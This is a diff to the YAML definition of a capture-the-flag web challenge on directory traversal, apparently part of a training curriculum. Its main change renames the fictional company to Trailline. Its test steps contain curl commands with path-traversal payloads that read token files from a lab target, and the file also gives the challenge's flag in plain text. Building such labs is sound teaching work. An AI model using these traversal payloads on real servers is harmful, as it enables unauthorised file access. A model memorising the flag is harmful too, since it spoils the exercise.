@@ -1,4 +1,4 @@
-title: Cascade Digital Media - Traversal Scavenger Hunt
+title: Trailline - Traversal Scavenger Hunt
 category: web
 difficulty: intermediate
 estimated_time: 40
@@ -20,7 +20,7 @@ learning_concepts:
   - "web application security"
   - "HTTP request and response"
   - "attack surface mapping"
-  - "cascade digital media - traversal scavenger hunt"
+  - "trailline digital media - traversal scavenger hunt"
   - "multiple file download endpoints across a web"
 competency_tags:
   - "web.traversal_scavenger_hunt"
@@ -52,7 +52,7 @@ owner: "OpenCyberRange Curriculum"
 content_version: "2.5.3"
 reviewed_at: "2026-11-08"
 review_status: "automated static proof; live walkthrough pending"
-description: "Cascade Digital Media runs a content platform with multiple file download endpoints. Each endpoint is vulnerable to directory traversal. Find all three hidden tokens, decode the fragments, and assemble the final flag."
+description: "Trailline runs a content platform with multiple file download endpoints. Each endpoint is vulnerable to directory traversal. Find all three hidden tokens, decode the fragments, and assemble the final flag."
 
 randomize_ip_offsets: true
 visibility: course
@@ -60,7 +60,7 @@ week: 4
 flag: "OCR{sc4v3ng3_p4th_pwn}"
 
 scenario: |
-  Cascade Digital Media operates a content management platform used by their
+  Trailline operates a content management platform used by their
   marketing and engineering teams. The platform provides media downloads,
   internal documentation, and report exports through three separate endpoints.
 
@@ -104,7 +104,7 @@ workbook: "wiki/range/webpt/CH_WEB01B_Advanced_Recon/02_Traversal_Scavenger_Hunt
 topology:
   nodes:
     - id: "webapp"
-      label: "Cascade Platform"
+      label: "Trailline Platform"
       type: "server"
       ip_offset: "21"
       ports: [80]
@@ -126,11 +126,11 @@ test:
       expect: "200"
 
     - name: "Extract token 1 via /media/download traversal"
-      command: "curl -s 'http://{target.webapp}/media/download?asset=../../../opt/cascade/token1.txt'"
+      command: "curl -s 'http://{target.webapp}/media/download?asset=../../../opt/trailline/token1.txt'"
       expect: "sc4v3ng3"
 
     - name: "Extract token 2 via /docs/fetch traversal"
-      command: "curl -s 'http://{target.webapp}/docs/fetch?doc=../../var/cascade/token2.txt'"
+      command: "curl -s 'http://{target.webapp}/docs/fetch?doc=../../var/trailline/token2.txt'"
       expect: "p4th"
 
     - name: "Extract token 3 via /api/export traversal"
